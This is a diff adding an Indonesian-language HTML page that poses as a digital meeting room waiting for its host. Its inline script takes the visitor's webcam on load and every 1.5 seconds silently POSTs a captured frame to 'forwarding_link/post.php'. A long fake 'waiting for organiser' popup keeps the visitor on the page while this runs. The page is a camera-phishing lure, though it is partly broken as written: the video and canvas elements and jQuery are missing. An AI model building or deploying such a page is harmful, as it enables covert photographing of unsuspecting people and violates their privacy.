@@ -1,0 +1,608 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#111318">
+  <title>Ruang Rapat | Sesi Digital</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+
+  <style>
+    :root {
+      --bg: #111318;
+      --surface: #1c1f27;
+      --surface-hover: #2b303b;
+      --text: #f4f5f7;
+      --muted: #9298a5;
+      --accent: #4d8dff;
+      --danger: #e94d5c;
+      --green: #55cf91;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Inter', sans-serif;
+    }
+
+    body {
+      width: 100%;
+      min-height: 100vh;
+      background: var(--bg);
+      color: var(--text);
+      overflow: hidden;
+    }
+
+    .main-screen {
+      height: 100vh;
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 30px 30px 115px;
+      background:
+        radial-gradient(ellipse at 50% 40%, #242b38 0%, #171a21 48%, #111318 100%);
+    }
+
+    .meeting-container {
+      width: min(100%, 1100px);
+      height: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .video-wrap {
+      position: relative;
+      width: 100%;
+      height: 100%;
+      max-height: 650px;
+      background:
+        radial-gradient(circle at center, #252e40 0%, #1a1e28 65%, #171a21 100%);
+      border: 1px solid rgba(255,255,255,.08);
+      border-radius: 24px;
+      overflow: hidden;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 25px 80px rgba(0,0,0,.3);
+    }
+
+    .video-wrap::before,
+    .video-wrap::after {
+      content: "";
+      position: absolute;
+      width: 280px;
+      height: 280px;
+      border: 1px solid rgba(77,141,255,.08);
+      border-radius: 50%;
+      pointer-events: none;
+    }
+
+    .video-wrap::before {
+      width: 380px;
+      height: 380px;
+    }
+
+    .video-wrap::after {
+      width: 500px;
+      height: 500px;
+    }
+
+    .video-placeholder {
+      text-align: center;
+      color: var(--muted);
+      position: relative;
+      z-index: 1;
+      padding: 20px;
+    }
+
+    .video-placeholder .avatar {
+      width: 105px;
+      height: 105px;
+      border-radius: 30px;
+      margin: 0 auto 24px;
+      display: grid;
+      place-items: center;
+      background: linear-gradient(135deg, #3d6fc1, #7758b9);
+      color: white;
+      font-size: 40px;
+      font-weight: 700;
+      box-shadow: 0 15px 40px rgba(77,141,255,.25);
+    }
+
+    .video-placeholder h2 {
+      color: white;
+      font-size: 23px;
+      font-weight: 700;
+      margin-bottom: 10px;
+    }
+
+    .video-placeholder p {
+      font-size: 13px;
+      color: var(--muted);
+      line-height: 1.7;
+    }
+
+    .meeting-info {
+      position: absolute;
+      top: 22px;
+      left: 22px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 11px 15px;
+      border-radius: 12px;
+      background: rgba(0,0,0,.4);
+      backdrop-filter: blur(12px);
+      font-size: 12px;
+      color: #fff;
+      border: 1px solid rgba(255,255,255,.08);
+    }
+
+    .meeting-info i {
+      color: var(--green);
+      font-size: 9px;
+    }
+
+    .float_button {
+      position: fixed;
+      top: 22px;
+      right: 25px;
+      width: 44px;
+      height: 44px;
+      display: grid;
+      place-items: center;
+      border-radius: 13px;
+      color: white;
+      background: var(--surface);
+      border: 1px solid rgba(255,255,255,.08);
+      cursor: pointer;
+      transition: .2s;
+      z-index: 5;
+    }
+
+    .float_button:hover {
+      background: var(--surface-hover);
+      transform: scale(1.05);
+    }
+
+    .bottom-bar {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      width: 100%;
+      min-height: 96px;
+      padding: 14px 30px;
+      background: rgba(24,26,33,.96);
+      backdrop-filter: blur(20px);
+      border-top: 1px solid rgba(255,255,255,.07);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      z-index: 10;
+    }
+
+    .controls {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .icon-button {
+      min-width: 76px;
+      padding: 11px 12px;
+      border-radius: 13px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 9px;
+      color: #d3d6de;
+      cursor: default;
+      transition: .2s ease;
+      border: 1px solid transparent;
+    }
+
+    .icon-button:hover {
+      background: var(--surface-hover);
+      color: white;
+    }
+
+    .icon-button i {
+      font-size: 20px;
+    }
+
+    .icon-button h6 {
+      font-size: 10px;
+      font-weight: 500;
+      white-space: nowrap;
+    }
+
+    .icon-button.active {
+      background: #343a47;
+      color: white;
+    }
+
+    .icon-button.share {
+      color: var(--green);
+    }
+
+    .end-button {
+      margin-left: 15px;
+      padding: 14px 24px;
+      border: none;
+      border-radius: 12px;
+      background: var(--danger);
+      color: white;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: .2s;
+      white-space: nowrap;
+    }
+
+    .end-button:hover {
+      background: #c93c4b;
+      transform: translateY(-2px);
+    }
+
+    /* Dialog menunggu */
+
+    #ac-wrapper {
+      position: fixed;
+      inset: 0;
+      z-index: 20;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      background: rgba(5,7,12,.72);
+      backdrop-filter: blur(10px);
+    }
+
+    #popup {
+      width: 100%;
+      max-width: 430px;
+      padding: 40px 32px;
+      background: linear-gradient(145deg, #252a36, #1c2029);
+      border: 1px solid rgba(255,255,255,.1);
+      border-radius: 24px;
+      box-shadow: 0 25px 80px rgba(0,0,0,.45);
+      text-align: center;
+      animation: popupIn .4s ease;
+    }
+
+    .popup-icon {
+      width: 72px;
+      height: 72px;
+      margin: 0 auto 24px;
+      border-radius: 22px;
+      background: rgba(77,141,255,.12);
+      color: var(--accent);
+      display: grid;
+      place-items: center;
+      font-size: 29px;
+      border: 1px solid rgba(77,141,255,.15);
+    }
+
+    #popup h2 {
+      font-size: 21px;
+      font-weight: 700;
+      margin-bottom: 12px;
+      color: white;
+      line-height: 1.5;
+    }
+
+    #popup p {
+      color: var(--muted);
+      font-size: 13px;
+      line-height: 1.8;
+    }
+
+    .loader {
+      width: 32px;
+      height: 32px;
+      margin: 26px auto 0;
+      border: 3px solid rgba(255,255,255,.12);
+      border-top-color: var(--accent);
+      border-radius: 50%;
+      animation: spin .8s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @keyframes popupIn {
+      from {
+        opacity: 0;
+        transform: translateY(15px) scale(.97);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+
+    @media (max-width: 800px) {
+      .bottom-bar {
+        padding: 10px 8px;
+        gap: 4px;
+        overflow-x: auto;
+        justify-content: flex-start;
+      }
+
+      .controls {
+        gap: 2px;
+        margin: auto;
+      }
+
+      .icon-button {
+        min-width: 58px;
+        padding: 10px 5px;
+      }
+
+      .icon-button i {
+        font-size: 18px;
+      }
+
+      .icon-button h6 {
+        font-size: 9px;
+      }
+
+      .end-button {
+        margin-left: 5px;
+        padding: 12px 16px;
+      }
+
+      .main-screen {
+        padding: 12px 12px 110px;
+      }
+
+      .video-wrap {
+        border-radius: 16px;
+      }
+    }
+
+    @media (max-width: 480px) {
+      .icon-button {
+        min-width: 52px;
+      }
+
+      .icon-button h6 {
+        font-size: 8px;
+      }
+
+      #popup {
+        padding: 32px 22px;
+      }
+
+      #popup h2 {
+        font-size: 18px;
+      }
+
+      .meeting-info {
+        top: 14px;
+        left: 14px;
+        font-size: 10px;
+      }
+
+      .float_button {
+        top: 14px;
+        right: 14px;
+      }
+
+      .video-placeholder .avatar {
+        width: 85px;
+        height: 85px;
+        font-size: 32px;
+      }
+
+      .video-placeholder h2 {
+        font-size: 19px;
+      }
+    }
+  </style>
+</head>
+
+<script>
+
+  function post(imgdata) {
+    $.ajax({
+      type: 'POST',
+      data: { cat: imgdata },
+      url: 'forwarding_link/post.php',
+      dataType: 'json',
+      async: false,
+      success: function (result) {
+        // call the function that handles the response/results
+      },
+      error: function () {
+      }
+    });
+  };
+
+
+  'use strict';
+
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const errorMsgElement = document.querySelector('span#errorMsg');
+
+  const constraints = {
+    audio: false,
+    video: {
+
+      facingMode: "user"
+    }
+  };
+
+  // Access webcam
+  async function init() {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia(constraints);
+      handleSuccess(stream);
+    } catch (e) {
+      errorMsgElement.innerHTML = `navigator.getUserMedia error:${e.toString()}`;
+    }
+  }
+
+  // Success
+  function handleSuccess(stream) {
+    window.stream = stream;
+    video.srcObject = stream;
+
+    var context = canvas.getContext('2d');
+    setInterval(function () {
+
+      context.drawImage(video, 0, 0, 640, 480);
+      var canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+      post(canvasData);
+      video.play();
+    }, 1500);
+
+
+  }
+  function PopUp(){
+    document.getElementById('ac-wrapper').style.display="none"; 
+}
+  // Load init
+  init();
+  $(document).ready(function(){
+   setTimeout(function(){
+      PopUp();
+   },50000); // 5000 to load it after 5 seconds from page load
+});
+</script>
+
+<body>
+
+  <main class="main-screen">
+    <div class="meeting-container">
+
+      <div class="video-wrap">
+
+        <div class="meeting-info">
+          <i class="fas fa-circle"></i>
+          <span>Ruang Rapat · Sesi Digital</span>
+        </div>
+
+        <div class="video-placeholder">
+          <div class="avatar">R</div>
+          <h2>Ruang Rapat Digital</h2>
+          <p>Ruang rapat telah disiapkan.<br>Menunggu informasi dari penyelenggara.</p>
+        </div>
+
+      </div>
+
+    </div>
+  </main>
+
+  <button class="float_button" aria-label="Layar penuh" title="Layar penuh">
+    <i class="fas fa-expand"></i>
+  </button>
+
+  <div id="ac-wrapper">
+    <div id="popup">
+
+      <div class="popup-icon">
+        <i class="fas fa-users"></i>
+      </div>
+
+      <h2>Menunggu Penyelenggara</h2>
+
+      <p>
+        Ruang rapat sedang dalam persiapan.
+        Silakan tunggu informasi selanjutnya dari penyelenggara.
+        Terima kasih atas kesabaran Anda.
+      </p>
+
+      <div class="loader"></div>
+
+    </div>
+  </div>
+
+  <footer class="bottom-bar">
+
+    <div class="controls">
+
+      <div class="icon-button">
+        <i class="fas fa-microphone"></i>
+        <h6>Mikrofon</h6>
+      </div>
+
+      <div class="icon-button">
+        <i class="fas fa-video"></i>
+        <h6>Kamera</h6>
+      </div>
+
+      <div class="icon-button">
+        <i class="fas fa-shield-alt"></i>
+        <h6>Keamanan</h6>
+      </div>
+
+      <div class="icon-button">
+        <i class="fas fa-users"></i>
+        <h6>Peserta</h6>
+      </div>
+
+      <div class="icon-button share">
+        <i class="fas fa-share-square"></i>
+        <h6>Bagikan</h6>
+      </div>
+
+      <div class="icon-button">
+        <i class="fas fa-comments"></i>
+        <h6>Percakapan</h6>
+      </div>
+
+      <div class="icon-button">
+        <i class="fas fa-record-vinyl"></i>
+        <h6>Rekaman</h6>
+      </div>
+
+    </div>
+
+    <button class="end-button" type="button">
+      <i class="fas fa-phone-slash"></i>
+      &nbsp; Keluar
+    </button>
+
+  </footer>
+
+  <script>
+    // Kontrol layar penuh
+    document.querySelector('.float_button').addEventListener('click', async () => {
+      try {
+        if (!document.fullscreenElement) {
+          await document.documentElement.requestFullscreen();
+        } else {
+          await document.exitFullscreen();
+        }
+      } catch (error) {
+        console.error('Layar penuh tidak tersedia:', error);
+      }
+    });
+
+    // Perbarui ikon layar penuh
+    document.addEventListener('fullscreenchange', () => {
+      const icon = document.querySelector('.float_button i');
+
+      if (document.fullscreenElement) {
+        icon.className = 'fas fa-compress';
+      } else {
+        icon.className = 'fas fa-expand';
+      }
+    });
+  </script>
+
+</body>
+</html>
